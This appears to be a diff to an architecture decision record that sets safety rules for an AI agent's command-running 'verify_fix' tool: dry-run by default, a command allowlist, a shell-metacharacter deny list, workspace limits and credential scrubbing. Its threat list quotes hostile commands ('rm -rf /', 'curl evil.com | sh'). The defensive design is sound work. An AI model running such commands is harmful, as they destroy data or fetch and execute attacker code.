@@ -2,7 +2,7 @@
 
 **Status:** Accepted  
 **Date:** 2026-09-10  
-**Deciders:** Project team  
+**Deciders:** Project team
 
 ---
 
@@ -11,6 +11,7 @@
 The `verify_fix` tool allows an AI agent to re-execute a failed command or run a proposed remediation command to test whether a fix succeeded.
 
 Direct execution of commands proposed by or retrieved from an automated memory store poses severe security hazards:
+
 - Command injection (`rm -rf /`, `curl evil.com | sh`, arbitrary binary execution)
 - Privilege escalation or lateral movement
 - Accidental destructive operations (`git reset --hard`, `npm publish`)
@@ -21,12 +22,15 @@ Direct execution of commands proposed by or retrieved from an automated memory s
 We enforce a strict four-layer defense-in-depth policy on all command executions in `CoMemor`:
 
 ### 1. Default to Dry-Run Mode
+
 - By default, all calls to `verify_fix` operate in `dryRun: true` mode.
-- In dry-run mode, the server parses the command, checks policies, and returns what *would* be executed without spawning any subprocess.
+- In dry-run mode, the server parses the command, checks policies, and returns what _would_ be executed without spawning any subprocess.
 - Live execution (`dryRun: false`) is rejected unless explicit approval criteria are met.
 
 ### 2. Strict Command Allowlist & Disallowlist
+
 Only explicitly recognized test, build, and package commands are allowed:
+
 - Allowed commands: `npm test`, `npm run build`, `npm run check`, `npx vitest`, `npx tsc`, `pnpm test`, `yarn test`, `cargo test`, `pytest`, `go test`.
 - Disallowed / Prohibited operations:
   - Shell metacharacters and chaining: `;`, `&`, `&&`, `|`, `||`, `>`, `<`, `$(...)`, `` `...` ``.
@@ -35,6 +39,7 @@ Only explicitly recognized test, build, and package commands are allowed:
   - Package installation scripts that can run postinstall hooks without sandbox review.
 
 ### 3. Execution Containment & Workspace Boundaries
+
 - Working directory (`cwd`) must be strictly inside the configured repository workspace root.
 - Path traversal outside workspace (`../`) is prohibited.
 - Execution environment variables are scrubbed; only minimal system PATH and safe Node environment variables are inherited. Sensitive credentials (`GITHUB_TOKEN`, `AWS_*`, `NPM_TOKEN`) are explicitly wiped from child process environments.
